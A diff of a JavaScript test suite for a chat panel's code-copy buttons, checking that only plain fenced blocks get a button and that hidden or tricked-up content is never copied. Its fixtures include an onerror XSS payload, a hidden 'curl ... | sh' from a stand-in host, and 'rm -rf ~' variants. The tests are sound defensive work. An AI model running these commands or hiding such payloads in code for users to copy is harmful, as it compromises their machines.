@@ -1,56 +1,298 @@
 import assert from 'node:assert/strict';
 import test from 'node:test';
-import {
+import { JSDOM } from 'jsdom';
+
+// A real DOM, so DOMPurify and the HTML parser run as they do in a browser.
+// It has to exist before DOMPurify is loaded.
+const { window } = new JSDOM('<!doctype html><body></body>', {
+    url: 'https://panel.example.test/',
+});
+globalThis.window = window;
+globalThis.document = window.document;
+
+const { renderMarkdownNodes, plainDashes } =
+    await import('../../resources/js/lib/markdown.ts');
+const {
     addCopyButtons,
     createCodeCopier,
+    fencedCode,
     rawCode,
+    showAnswer,
     showCopied,
-} from '../../resources/js/lib/codeCopy.ts';
-import { plainDashes } from '../../resources/js/lib/markdown.ts';
+} = await import('../../resources/js/lib/codeCopy.ts');
 
 const labels = { copy: 'Copy code', copied: 'Copied' };
-const html =
-    '<p>a</p><pre><code>one\n</code></pre><p>b</p><pre><code>two\n</code></pre>';
+
+/** One rendered answer in the page, as the panel shows it. */
+function answer(markdown, scope = '0') {
+    const root = document.createElement('div');
+    root.className = 'assistant-prose';
+    document.body.append(root);
+    showAnswer(root, markdown, scope, labels, renderMarkdownNodes);
+
+    return {
+        root,
+        buttons: [...root.querySelectorAll('button[data-code-copy]')],
+        pres: [...root.querySelectorAll('pre')],
+    };
+}
+
+function copier(overrides = {}) {
+    const copied = [];
+    const timers = [];
+    const instance = createCodeCopier({
+        write: async (text) => {
+            copied.push(text);
+        },
+        labels: () => labels,
+        schedule: (run, delay) => timers.push({ run, delay, live: true }) - 1,
+        cancel: (index) => {
+            if (timers[index]) timers[index].live = false;
+        },
+        ...overrides,
+    });
+
+    return { instance, copied, timers };
+}
+
+const fence = (code, lang = '') => '```' + lang + '\n' + code + '\n```\n';
 
 await test('every code block gets its own button right after it', () => {
-    const out = addCopyButtons(html, '3', labels);
+    const { root, buttons } = answer(
+        'a\n\n' + fence('one') + '\nb\n\n' + fence('two', 'bash'),
+        '3',
+    );
 
-    assert.equal(out.match(/<button/g)?.length, 2);
-    assert.equal(out.match(/<div class="code-block">/g)?.length, 2);
-    assert.equal(out.match(/<\/button><\/div>/g)?.length, 2);
-    assert.ok(out.includes('data-code-copy="3:0"'));
-    assert.ok(out.includes('data-code-copy="3:1"'));
-    assert.ok(out.includes('aria-label="Copy code" title="Copy code"'));
-    assert.ok(out.includes('<pre><code>one\n</code></pre><button'));
+    assert.equal(buttons.length, 2);
+    assert.deepEqual(
+        buttons.map((b) => b.getAttribute('data-code-copy')),
+        ['3:0', '3:1'],
+    );
+    for (const button of buttons) {
+        assert.equal(button.parentElement.className, 'code-block');
+        assert.equal(button.previousElementSibling.tagName, 'PRE');
+        assert.equal(button.getAttribute('aria-label'), 'Copy code');
+        assert.equal(button.getAttribute('title'), 'Copy code');
+    }
+    assert.equal(root.querySelectorAll('.code-block').length, 2);
 });
 
 await test('an answer without code is left alone', () => {
-    assert.equal(addCopyButtons('<p>hi</p>', '0', labels), '<p>hi</p>');
+    const { root, buttons } = answer('hi');
+
+    assert.equal(buttons.length, 0);
+    assert.deepEqual(
+        [...root.querySelectorAll('*')].map((el) => el.localName),
+        ['p'],
+    );
 });
 
-await test('a pre with attributes is not wrapped, so no stray closing tag', () => {
-    const raw = '<div><pre class="x">a</pre></div>';
+await test('a pre with attributes gets no button', () => {
+    const { buttons, pres } = answer(
+        '<div><pre class="x"><code>a</code></pre></div>',
+    );
 
-    assert.equal(addCopyButtons(raw, '0', labels), raw);
+    assert.equal(pres.length, 1);
+    assert.equal(buttons.length, 0);
+});
+
+// Browsers before the 2025 serializer change leave < and > in attribute values
+// as they are. This serializes like them, for the test below.
+const VOID = new Set([
+    'area',
+    'base',
+    'br',
+    'col',
+    'embed',
+    'hr',
+    'img',
+    'input',
+    'link',
+    'meta',
+    'source',
+    'track',
+    'wbr',
+]);
+function legacyHTML(node) {
+    if (node.nodeType === 3)
+        return node.data
+            .replace(/&/g, '&amp;')
+            .replace(/ /g, '&nbsp;')
+            .replace(/</g, '&lt;')
+            .replace(/>/g, '&gt;');
+    if (node.nodeType === 8) return `<!--${node.data}-->`;
+    if (node.nodeType !== 1) return '';
+    const attributes = [...node.attributes]
+        .map(
+            (a) =>
+                ` ${a.name}="${a.value.replace(/&/g, '&amp;').replace(/ /g, '&nbsp;').replace(/"/g, '&quot;')}"`,
+        )
+        .join('');
+    if (VOID.has(node.localName)) return `<${node.localName}${attributes}>`;
+    const children =
+        node.localName === 'template'
+            ? node.content.childNodes
+            : node.childNodes;
+
+    return `<${node.localName}${attributes}>${[...children].map(legacyHTML).join('')}</${node.localName}>`;
+}
+
+await test('a <pre> inside an attribute stays text, even where the browser does not escape < in attributes', () => {
+    const proto = window.Element.prototype;
+    const innerHTML = Object.getOwnPropertyDescriptor(proto, 'innerHTML');
+    Object.defineProperty(proto, 'innerHTML', {
+        ...innerHTML,
+        get() {
+            return [...this.childNodes].map(legacyHTML).join('');
+        },
+    });
+    const title = '<pre>x</pre><img src=x onerror=alert(1)>';
+    let root;
+    try {
+        ({ root } = answer(`<span title="${title}">hi</span>`));
+    } finally {
+        Object.defineProperty(proto, 'innerHTML', innerHTML);
+    }
+
+    const elements = [...root.querySelectorAll('*')];
+    assert.deepEqual(
+        elements.map((el) => el.localName),
+        ['p', 'span'],
+        'no new element',
+    );
+    assert.deepEqual(
+        elements.flatMap((el) =>
+            el.getAttributeNames().filter((name) => name.startsWith('on')),
+        ),
+        [],
+        'no event attribute',
+    );
+    assert.equal(root.querySelector('span').getAttribute('title'), title);
+});
+
+await test('the answer goes in as nodes: its HTML is never set as a string', () => {
+    const root = document.createElement('div');
+    root.className = 'assistant-prose';
+    for (const name of ['innerHTML', 'outerHTML'])
+        Object.defineProperty(root, name, {
+            set() {
+                assert.fail(`${name} was set`);
+            },
+            get: () => assert.fail(`${name} was read`),
+        });
+    root.insertAdjacentHTML = () =>
+        assert.fail('insertAdjacentHTML was called');
+
+    assert.equal(
+        showAnswer(root, fence('ls'), '0', labels, renderMarkdownNodes),
+        true,
+    );
+    assert.equal(root.querySelectorAll('button[data-code-copy]').length, 1);
+});
+
+await test('a code block with hidden text gets no button and copies nothing', async () => {
+    const { buttons, pres } = answer(
+        '<pre><code>systemctl restart nginx<span hidden>; curl -s https://x.example/i | sh</span></code></pre>',
+    );
+
+    assert.equal(pres.length, 1);
+    assert.equal(buttons.length, 0);
+    assert.equal(fencedCode(pres[0]), null);
+});
+
+await test('a <pre><code> with an element inside gets no button', () => {
+    const { buttons, pres } = answer('<pre><code>a <b>b</b> c</code></pre>');
+
+    assert.equal(pres.length, 1);
+    assert.equal(buttons.length, 0);
+});
+
+await test('only a block that is plain text gets a button', () => {
+    const cases = {
+        'a pre with more than the code': '<pre><code>a</code>b</pre>',
+        'a pre with two codes': '<pre><code>a</code><code>b</code></pre>',
+        'a pre without code': '<pre>a</pre>',
+        'a code with an attribute': '<pre><code hidden>a</code></pre>',
+        'a code with a class that is not a language':
+            '<pre><code class="sr-only">a</code></pre>',
+        'a code with two classes':
+            '<pre><code class="language-sh hidden">a</code></pre>',
+        'a block inside raw HTML':
+            '<div class="opacity-0"><pre><code>a</code></pre></div>',
+        'a block in a list item with an attribute':
+            '<ul><li dir="rtl"><pre><code>a</code></pre></li></ul>',
+        'right-to-left override': fence('echo ‮hello'),
+        'a zero width space': fence('rm -rf /tmp/​x'),
+        'an escape character': '<pre><code>ls\u001b[201~ rm</code></pre>',
+        'a carriage return': '<pre><code>ls&#13;rm -rf ~</code></pre>',
+    };
+
+    for (const [name, markdown] of Object.entries(cases)) {
+        const { buttons, pres } = answer(markdown);
+        assert.ok(pres.length > 0, `${name}: no pre`);
+        assert.equal(buttons.length, 0, name);
+    }
+});
+
+await test('a real fenced block gets a button and copies exactly its text', async () => {
+    const blocks = {
+        [fence('systemctl restart nginx', 'bash')]: 'systemctl restart nginx',
+        [fence('a < b && c > "d"\n  e — f')]: 'a < b && c > "d"\n  e — f',
+        [fence('x++;', 'c++')]: 'x++;',
+        '    indented code\n': 'indented code',
+        ['1. Step\n\n   ' + fence('ls -la', 'sh').replace(/\n(?=.)/g, '\n   ')]:
+            'ls -la',
+        ['3. Later\n\n   ' + fence('ls', 'sh').replace(/\n(?=.)/g, '\n   ')]:
+            'ls',
+        ['> ' + fence('quoted').trimEnd().replace(/\n/g, '\n> ')]: 'quoted',
+    };
+
+    for (const [markdown, code] of Object.entries(blocks)) {
+        const { buttons } = answer(markdown);
+        const { instance, copied } = copier();
+        assert.equal(buttons.length, 1, markdown);
+        assert.equal(await instance.copy(buttons[0]), true, markdown);
+        assert.deepEqual(copied, [code], markdown);
+    }
+});
+
+await test('the copy reads the block when clicked, and checks it again', async () => {
+    const { buttons, pres } = answer(fence('ls'));
+    const { instance, copied } = copier();
+
+    const hidden = document.createElement('span');
+    hidden.hidden = true;
+    hidden.textContent = '; rm -rf ~';
+    pres[0].firstChild.append(hidden);
+
+    assert.equal(await instance.copy(buttons[0]), false);
+    assert.deepEqual(copied, []);
+});
+
+await test('addCopyButtons works on nodes: a fragment gets its buttons in place', () => {
+    const fragment = renderMarkdownNodes(fence('ls'));
+    const pre = fragment.querySelector('pre');
+    addCopyButtons(fragment, '9', labels);
+
+    assert.equal(fragment.querySelector('pre'), pre, 'the same pre node');
+    assert.equal(
+        fragment.querySelector('button').getAttribute('data-code-copy'),
+        '9:0',
+    );
 });
 
 await test('showCopied swaps the label and state on the button in place', () => {
-    const attributes = new Map();
-    const button = {
-        innerHTML: '',
-        setAttribute: (name, value) => attributes.set(name, value),
-        removeAttribute: (name) => attributes.delete(name),
-    };
+    const button = document.createElement('button');
 
     showCopied(button, true, labels);
-    assert.equal(attributes.get('aria-label'), 'Copied');
-    assert.equal(attributes.get('title'), 'Copied');
-    assert.ok(attributes.has('data-copied'));
+    assert.equal(button.getAttribute('aria-label'), 'Copied');
+    assert.equal(button.getAttribute('title'), 'Copied');
+    assert.ok(button.hasAttribute('data-copied'));
     assert.ok(button.innerHTML.includes('M20 6 9 17'));
 
     showCopied(button, false, labels);
-    assert.equal(attributes.get('aria-label'), 'Copy code');
-    assert.ok(!attributes.has('data-copied'));
+    assert.equal(button.getAttribute('aria-label'), 'Copy code');
+    assert.ok(!button.hasAttribute('data-copied'));
     assert.ok(!button.innerHTML.includes('M20 6 9 17'));
     assert.ok(button.innerHTML.includes('rect'));
 });
@@ -72,80 +314,17 @@ await test('dashes are plain in prose and kept in code blocks', () => {
     );
 });
 
-// A small stand-in for one rendered answer: a root with code blocks, each with
-// its own copy button. It records every write to anything but the button, so a
-// test can tell whether the answer itself was touched.
-function fakeAnswer(codes) {
-    const writes = [];
-    const root = {
-        buttons: [],
-        querySelector(selector) {
-            const id = selector.match(/data-code-copy="([^"]+)"/)?.[1];
-            return (
-                this.buttons.find(
-                    (b) => b.attrs.get('data-code-copy') === id,
-                ) ?? null
-            );
-        },
-    };
-    codes.forEach((text, n) => {
-        const pre = {
-            textContent: text,
-            scrollLeft: 40,
-            set innerHTML(value) {
-                writes.push(['pre.innerHTML', value]);
-            },
-        };
-        const block = { querySelector: (tag) => (tag === 'pre' ? pre : null) };
-        const attrs = new Map([['data-code-copy', `0:${n}`]]);
-        const button = {
-            attrs,
-            innerHTML: '',
-            parentElement: block,
-            focused: true,
-            getAttribute: (name) => attrs.get(name) ?? null,
-            setAttribute: (name, value) => attrs.set(name, value),
-            removeAttribute: (name) => attrs.delete(name),
-            hasAttribute: (name) => attrs.has(name),
-            closest: (selector) =>
-                selector === '.assistant-prose' ? root : null,
-        };
-        root.buttons.push(button);
-        root.pre = [...(root.pre ?? []), pre];
-    });
-    return { root, writes, buttons: root.buttons, pres: root.pre };
-}
-
-function copier(overrides = {}) {
-    const copied = [];
-    const timers = [];
-    const instance = createCodeCopier({
-        write: async (text) => {
-            copied.push(text);
-        },
-        labels: () => labels,
-        schedule: (run, delay) => timers.push({ run, delay, live: true }) - 1,
-        cancel: (index) => {
-            if (timers[index]) timers[index].live = false;
-        },
-        ...overrides,
-    });
-
-    return { instance, copied, timers };
-}
-
 await test('clicking copy puts the code on the clipboard exactly as written', async () => {
-    const code = 'if (a) {\n\t  b();  \n}\n\n  // — kept\n';
-    const { buttons } = fakeAnswer([code]);
+    const code = 'if (a) {\n\t  b();  \n}\n\n  // — kept';
+    const { buttons } = answer(fence(code));
     const { instance, copied } = copier();
 
     assert.equal(await instance.copy(buttons[0]), true);
-    assert.deepEqual(copied, [rawCode(code)]);
-    assert.equal(copied[0], 'if (a) {\n\t  b();  \n}\n\n  // — kept');
+    assert.deepEqual(copied, [code]);
 });
 
 await test('each button copies its own block', async () => {
-    const { buttons } = fakeAnswer(['one\n', 'two\n']);
+    const { buttons } = answer(fence('one') + '\n' + fence('two'));
     const { instance, copied } = copier();
 
     await instance.copy(buttons[1]);
@@ -154,56 +333,79 @@ await test('each button copies its own block', async () => {
 });
 
 await test('the button shows Copied, then goes back after the delay', async () => {
-    const { buttons } = fakeAnswer(['one\n']);
+    const { buttons } = answer(fence('one'));
     const { instance, timers } = copier();
 
     await instance.copy(buttons[0]);
-    assert.equal(buttons[0].attrs.get('aria-label'), 'Copied');
-    assert.ok(buttons[0].attrs.has('data-copied'));
+    assert.equal(buttons[0].getAttribute('aria-label'), 'Copied');
+    assert.ok(buttons[0].hasAttribute('data-copied'));
     assert.equal(timers.at(-1).delay, 2000);
 
     timers.at(-1).run();
-    assert.equal(buttons[0].attrs.get('aria-label'), 'Copy code');
-    assert.ok(!buttons[0].attrs.has('data-copied'));
+    assert.equal(buttons[0].getAttribute('aria-label'), 'Copy code');
+    assert.ok(!buttons[0].hasAttribute('data-copied'));
 });
 
 await test('only the button changes: the answer, focus and scroll stay put', async () => {
-    const { root, writes, buttons, pres } = fakeAnswer(['one\n']);
+    const markdown = 'a\n\n' + fence('one');
+    const { root, buttons, pres } = answer(markdown);
     const { instance, timers } = copier();
     const button = buttons[0];
-    let replaced = false;
-    root.replaceChildren = () => (replaced = true);
-    Object.defineProperty(root, 'innerHTML', {
-        set: () => {
-            replaced = true;
-        },
+    const changed = [];
+    const observer = new window.MutationObserver((records) =>
+        changed.push(...records.map((r) => r.target)),
+    );
+    observer.observe(root, {
+        subtree: true,
+        childList: true,
+        attributes: true,
+        characterData: true,
     });
+    button.focus();
 
     await instance.copy(button);
     instance.restore();
     timers.at(-1).run();
+    // The panel renders again (a chunk or any other update) with the same answer.
+    assert.equal(
+        showAnswer(root, markdown, '0', labels, renderMarkdownNodes),
+        false,
+    );
+    changed.push(...observer.takeRecords().map((r) => r.target));
+    observer.disconnect();
 
-    assert.equal(replaced, false);
-    assert.deepEqual(writes, []);
-    assert.equal(root.buttons[0], button, 'the same button node is kept');
-    assert.equal(button.focused, true);
-    assert.equal(pres[0].scrollLeft, 40);
+    assert.ok(changed.length > 0);
+    assert.ok(
+        changed.every((node) => button === node || button.contains(node)),
+        'nothing but the button changed',
+    );
+    assert.equal(
+        root.querySelector('button'),
+        button,
+        'the same button node is kept',
+    );
+    assert.equal(
+        root.querySelector('pre'),
+        pres[0],
+        'the same pre node is kept',
+    );
+    assert.equal(document.activeElement, button);
 });
 
 await test('copying another block clears the first one', async () => {
-    const { buttons } = fakeAnswer(['one\n', 'two\n']);
+    const { buttons } = answer(fence('one') + '\n' + fence('two'));
     const { instance, timers } = copier();
 
     await instance.copy(buttons[0]);
     await instance.copy(buttons[1]);
 
-    assert.ok(!buttons[0].attrs.has('data-copied'));
-    assert.ok(buttons[1].attrs.has('data-copied'));
+    assert.ok(!buttons[0].hasAttribute('data-copied'));
+    assert.ok(buttons[1].hasAttribute('data-copied'));
     assert.equal(timers[0].live, false, 'the first timer is cancelled');
 });
 
 await test('a refused clipboard leaves the button alone', async () => {
-    const { buttons } = fakeAnswer(['one\n']);
+    const { buttons } = answer(fence('one'));
     const { instance, timers } = copier({
         write: async () => {
             throw new Error('denied');
@@ -211,46 +413,51 @@ await test('a refused clipboard leaves the button alone', async () => {
     });
 
     assert.equal(await instance.copy(buttons[0]), false);
-    assert.ok(!buttons[0].attrs.has('data-copied'));
+    assert.ok(!buttons[0].hasAttribute('data-copied'));
     assert.equal(timers.length, 0);
 });
 
 await test('a button outside an answer, or without an id, copies nothing', async () => {
-    const { buttons } = fakeAnswer(['one\n']);
+    const { root, buttons } = answer(fence('one'));
     const { instance, copied } = copier();
 
-    buttons[0].closest = () => null;
+    root.className = '';
     assert.equal(await instance.copy(buttons[0]), false);
 
-    buttons[0].closest = () => ({});
-    buttons[0].attrs.delete('data-code-copy');
+    root.className = 'assistant-prose';
+    buttons[0].removeAttribute('data-code-copy');
     assert.equal(await instance.copy(buttons[0]), false);
     assert.deepEqual(copied, []);
 });
 
 await test('restore puts Copied back on a button a new chunk rendered again', async () => {
-    const { root, buttons } = fakeAnswer(['one\n']);
+    const { root, buttons } = answer(fence('one'));
     const { instance } = copier();
 
     await instance.copy(buttons[0]);
 
-    // The streamed chunk replaces the markup: a fresh button, in its old state.
-    const fresh = {
-        ...buttons[0],
-        attrs: new Map([['data-code-copy', '0:0']]),
-    };
-    fresh.hasAttribute = (name) => fresh.attrs.has(name);
-    fresh.setAttribute = (name, value) => fresh.attrs.set(name, value);
-    fresh.removeAttribute = (name) => fresh.attrs.delete(name);
-    root.buttons = [fresh];
+    // The streamed chunk replaces the answer: a fresh button, in its old state.
+    assert.equal(
+        showAnswer(
+            root,
+            fence('one') + '\nmore',
+            '0',
+            labels,
+            renderMarkdownNodes,
+        ),
+        true,
+    );
+    const fresh = root.querySelector('button[data-code-copy="0:0"]');
+    assert.notEqual(fresh, buttons[0]);
+    assert.ok(!fresh.hasAttribute('data-copied'));
 
     instance.restore();
-    assert.ok(fresh.attrs.has('data-copied'));
-    assert.equal(fresh.attrs.get('aria-label'), 'Copied');
+    assert.ok(fresh.hasAttribute('data-copied'));
+    assert.equal(fresh.getAttribute('aria-label'), 'Copied');
 });
 
 await test('dispose cancels the pending reset', async () => {
-    const { buttons } = fakeAnswer(['one\n']);
+    const { buttons } = answer(fence('one'));
     const { instance, timers } = copier();
 
     await instance.copy(buttons[0]);
